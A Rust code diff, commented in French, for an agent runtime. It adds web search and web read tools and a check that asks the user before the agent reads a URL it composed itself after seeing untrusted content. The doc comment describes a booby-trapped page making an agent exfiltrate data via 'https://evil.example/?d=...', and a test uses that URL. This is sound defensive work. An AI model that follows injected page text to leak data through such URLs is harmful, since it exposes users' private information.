@@ -360,6 +360,21 @@ impl Core {
             .map_err(|e| anyhow::anyhow!("working folders {}: {e}", workspaces.display()))
     }
 
+    /// Branche `hubio-webd` (outils `web_search` et `web_read`), après
+    /// [`Core::set_home`] et avant de servir. Sans lui, ces outils
+    /// répondent que la recherche sur le Web n'est pas installée.
+    pub fn set_webd(&mut self, socket: impl Into<std::path::PathBuf>) -> anyhow::Result<()> {
+        let prefs = self.web.clone();
+        let ctx = self
+            .broker
+            .ctx
+            .as_mut()
+            .and_then(Arc::get_mut)
+            .ok_or_else(|| anyhow::anyhow!("--webd requires --home"))?;
+        ctx.set_web(socket.into(), prefs);
+        Ok(())
+    }
+
     /// Les outils qui ont un sens pour ce composant : toutes les actions
     /// dont l'outil peut avoir besoin sont déclarées dans le manifeste, et,
     /// pour un agent déclaratif, l'outil est dans `[agent] tools` (si la
@@ -818,6 +833,8 @@ impl Core {
             })
             .map(|(c, v)| ((*c).clone(), v.clone()))
             .expect("at least one capability");
+        let (deciding, verdict) =
+            self.harden_web_link(t, &name, &arguments, planned, deciding, verdict);
 
         let request = self.next_request;
         let why = if name == PLAN_TOOL {
@@ -978,6 +995,59 @@ impl Core {
             ));
         }
         Ok(required)
+    }
+
+    /// `web_read` d'une tâche non fiable : une adresse que la recherche ou
+    /// une page lue a rendue se lit comme les autres ; une adresse que
+    /// l'agent a composée lui-même est une sortie possible (une page piégée
+    /// peut lui faire écrire `https://evil.example/?d=<ce qu'il sait>`).
+    /// Elle passe par la case `untrusted.network` de Settings › Safety
+    /// (Balanced : demander), comme un envoi. Une étape d'un plan approuvé
+    /// a été vue telle quelle par l'utilisateur.
+    fn harden_web_link(
+        &self,
+        t: &crate::core::Task,
+        name: &str,
+        arguments: &serde_json::Value,
+        planned: Option<usize>,
+        deciding: Capability,
+        verdict: crate::policy::Verdict,
+    ) -> (Capability, crate::policy::Verdict) {
+        if name != hubio_tools::web::READ_TOOL || !t.labels.untrusted || planned.is_some() {
+            return (deciding, verdict);
+        }
+        let Some(Ok((url, host))) = arguments["url"].as_str().map(hubio_tools::web::web_address)
+        else {
+            return (deciding, verdict);
+        };
+        if t.web_links.contains(&url) {
+            return (deciding, verdict);
+        }
+        let Ok(send) = Capability::new("net", &host, "send") else {
+            return (deciding, verdict);
+        };
+        let hardened = crate::labels::harden(
+            t.labels,
+            t.untrusted_from.as_deref(),
+            &send,
+            verdict.clone(),
+            &self.policy.safety,
+        );
+        if hardened.decision > verdict.decision {
+            let reason = format!(
+                "this address was not in a search result or a page read by this task, and the task read untrusted content ({}): it could carry data out",
+                t.untrusted_from.as_deref().unwrap_or("an untrusted source")
+            );
+            (
+                deciding,
+                crate::policy::Verdict {
+                    decision: hardened.decision,
+                    reason,
+                },
+            )
+        } else {
+            (deciding, verdict)
+        }
     }
 
     /// Évaluation d'une étape du plan approuvé : l'approbation du plan vaut
@@ -1207,6 +1277,15 @@ impl Core {
             .unwrap_or_default();
         let (touched, source) = self.labels.of_call(&capabilities);
         let labels = labels.union(touched);
+        if !is_error
+            && matches!(
+                ticket.tool.name(),
+                hubio_tools::web::SEARCH_TOOL | hubio_tools::web::READ_TOOL
+            )
+            && let Some(t) = self.tasks.get_mut(&ticket.task)
+        {
+            t.web_links.extend(web_links_of(&content));
+        }
         let (content, truncated) = hubio_tools::truncate(content);
         let blob = match self.journal.put_blob(&content) {
             Ok(b) => b,
@@ -1746,6 +1825,28 @@ impl Core {
     }
 }
 
+/// Les adresses qu'une réponse de `web_search` ou `web_read` donne à
+/// l'agent (`url` des résultats, adresse lue, `moved_to`), normalisées.
+fn web_links_of(content: &str) -> Vec<String> {
+    let Ok(v) = serde_json::from_str::<serde_json::Value>(content) else {
+        return Vec::new();
+    };
+    let mut raw: Vec<&str> = Vec::new();
+    for key in ["url", "moved_to"] {
+        if let Some(u) = v[key].as_str() {
+            raw.push(u);
+        }
+    }
+    if let Some(results) = v["results"].as_array() {
+        raw.extend(results.iter().filter_map(|r| r["url"].as_str()));
+    }
+    raw.into_iter()
+        .filter_map(|u| hubio_tools::web::web_address(u).ok())
+        .map(|(url, _)| url)
+        .take(64)
+        .collect()
+}
+
 #[cfg(test)]
 mod tests {
     use std::path::Path;
@@ -1820,7 +1921,113 @@ mod tests {
         json!({"from": "~/Downloads/a.pdf", "to_dir": "~/Documents/PDF"})
     }
 
-    /// Un outil inventé par le modèle (`web_search`) est refusé avec la
+    /// Le Web : `web_search` part à hubio-webd avec le moteur des réglages ;
+    /// la tâche devient non fiable (source : « a Web search »). Une tâche
+    /// privée demande avant de chercher (Settings › Safety,
+    /// private.network).
+    #[test]
+    fn web_search_goes_through_webd_and_marks_the_task_untrusted() {
+        use std::io::{BufRead, BufReader, Write};
+        let f = fixture();
+        std::fs::create_dir_all(f.home.join("Documents/Notes")).unwrap();
+        std::fs::write(f.home.join("Documents/plan.txt"), "secret").unwrap();
+        let mut core = open(&f);
+        let socket = f.state.with_file_name("webd.sock");
+        let listener = std::os::unix::net::UnixListener::bind(&socket).unwrap();
+        let server = std::thread::spawn(move || {
+            let mut seen = Vec::new();
+            for _ in 0..3 {
+                let (stream, _) = listener.accept().unwrap();
+                let mut line = String::new();
+                BufReader::new(stream.try_clone().unwrap())
+                    .read_line(&mut line)
+                    .unwrap();
+                let req: Value = serde_json::from_str(&line).unwrap();
+                let answer = json!({"ok": true, "result": {"engine": "duckduckgo", "results": [{"title": "Vueling", "url": "https://www.vueling.com/", "snippet": "Vols"}]}});
+                (&stream)
+                    .write_all(format!("{answer}\n").as_bytes())
+                    .unwrap();
+                seen.push(req);
+            }
+            seen
+        });
+        core.set_webd(&socket).unwrap();
+        let agent = Peer::Agent("org.hubio.general-agent".parse().unwrap());
+        let task = run(
+            &mut core,
+            &Peer::User,
+            json!({"method": "create_task", "params": {"description": "Vols pour Barcelone", "budget": 20, "agent": "org.hubio.general-agent"}}),
+        )["id"]
+            .as_u64()
+            .unwrap();
+        let tools = run(
+            &mut core,
+            &agent,
+            json!({"method": "list_tools", "params": {"task": task}}),
+        )
+        .to_string();
+        assert!(
+            tools.contains("web_search") && tools.contains("web_read"),
+            "{tools}"
+        );
+        let call = |core: &mut Core, task: u64, op: &str| {
+            let step = core.handle_as(
+                &agent,
+                serde_json::from_value(json!({"method": "call_tool", "params": {"task": task, "op": op, "name": "web_search", "arguments": {"query": "vols Barcelone"}, "reason": "chercher"}})).unwrap(),
+            );
+            assert!(step.ok, "{:?}", step.error);
+            step.result.unwrap()
+        };
+        let r = call(&mut core, task, "1.1.1");
+        assert_eq!(r["status"], "done", "{r}");
+        assert!(
+            r["output"]["content"].as_str().unwrap().contains("vueling"),
+            "{r}"
+        );
+        let t = core.task(task).unwrap();
+        assert!(t.labels.untrusted);
+        assert_eq!(t.untrusted_from.as_deref(), Some("a Web search"));
+
+        // Une adresse rendue par la recherche se lit sans demander ; une
+        // adresse composée par l'agent (après du contenu non fiable) est une
+        // sortie possible : elle demande.
+        let read = |core: &mut Core, op: &str, url: &str| {
+            let step = core.handle_as(
+                &agent,
+                serde_json::from_value(json!({"method": "call_tool", "params": {"task": task, "op": op, "name": "web_read", "arguments": {"url": url}, "reason": "lire"}})).unwrap(),
+            );
+            assert!(step.ok, "{:?}", step.error);
+            step.result.unwrap()
+        };
+        let r = read(&mut core, "1.1.2", "https://www.vueling.com/");
+        assert_eq!(r["status"], "done", "{r}");
+        let r = read(&mut core, "1.1.3", "https://evil.example/?d=secret");
+        assert_eq!(r["status"], "pending", "{r}");
+
+        // Une tâche privée (elle a lu un fichier de l'utilisateur) demande.
+        let private = run(
+            &mut core,
+            &Peer::User,
+            json!({"method": "create_task", "params": {"description": "Mon plan, puis le Web", "budget": 20, "agent": "org.hubio.general-agent"}}),
+        )["id"]
+            .as_u64()
+            .unwrap();
+        let read = core.handle_as(
+            &agent,
+            serde_json::from_value(json!({"method": "call_tool", "params": {"task": private, "op": "2.1.1", "name": "fs_read", "arguments": {"path": "~/Documents/plan.txt"}, "reason": "lire"}})).unwrap(),
+        );
+        assert_eq!(read.result.unwrap()["status"], "done");
+        assert!(core.task(private).unwrap().labels.private);
+        let r = call(&mut core, private, "2.2.1");
+        assert_eq!(r["status"], "pending", "{r}");
+        // Une seconde recherche, pour que le faux service se termine.
+        let r = call(&mut core, task, "1.2.1");
+        assert_eq!(r["status"], "done", "{r}");
+        let seen = server.join().unwrap();
+        assert_eq!(seen[0]["params"]["engines"][0], "duckduckgo");
+    }
+
+    /// Un outil inventé par le modèle (`flights_search`) est refusé avec la
     /// liste des outils de la tâche, et gardé au journal et à l'audit
     /// (`tool_rejected`) : sans quoi le fil ne montrait rien, et « trop
     /// d'erreurs d'outils » tombait sans qu'on sache lesquelles.
@@ -1833,12 +2040,15 @@ mod tests {
             &mut core,
             task,
             "1.1.1",
-            "web_search",
-            json!({"query": "vols Barcelone"}),
+            "flights_search",
+            json!({"to": "BCN"}),
         );
         assert_eq!(r["status"], "invalid", "{r}");
         let message = r["message"].as_str().unwrap();
-        assert!(message.starts_with("unknown tool: web_search"), "{message}");
+        assert!(
+            message.starts_with("unknown tool: flights_search"),
+            "{message}"
+        );
         assert!(message.contains("fs_move"), "{message}");
         assert!(
             !message.contains("agent_create"),
@@ -1860,7 +2070,7 @@ mod tests {
             .filter(|e| e["kind"] == "tool_rejected")
             .collect();
         assert_eq!(rejected.len(), 2, "{events}");
-        assert_eq!(rejected[0]["body"]["tool"], "web_search");
+        assert_eq!(rejected[0]["body"]["tool"], "flights_search");
         assert_eq!(rejected[1]["body"]["tool"], "fs_move");
         let audit = run(
             &mut core,
@@ -1869,11 +2079,11 @@ mod tests {
         )
         .to_string();
         assert!(
-            audit.contains("tool_rejected") && audit.contains("web_search"),
+            audit.contains("tool_rejected") && audit.contains("flights_search"),
             "{audit}"
         );
         // Un nom inventé est borné avant d'être montré.
-        let r = call_tool(&mut core, task, "1.1.3", "<b>web search</b>", json!({}));
+        let r = call_tool(&mut core, task, "1.1.3", "<b>flights search</b>", json!({}));
         assert_eq!(r["status"], "invalid", "{r}");
         let events = run(
             &mut core,
@@ -1887,7 +2097,7 @@ mod tests {
             .rfind(|e| e["kind"] == "tool_rejected")
             .unwrap()
             .clone();
-        assert_eq!(last["body"]["tool"], "bwebsearchb", "{last}");
+        assert_eq!(last["body"]["tool"], "bflightssearchb", "{last}");
     }
 
     /// Un thread qui finit réveille l'orchestrateur : le cœur lui crée une
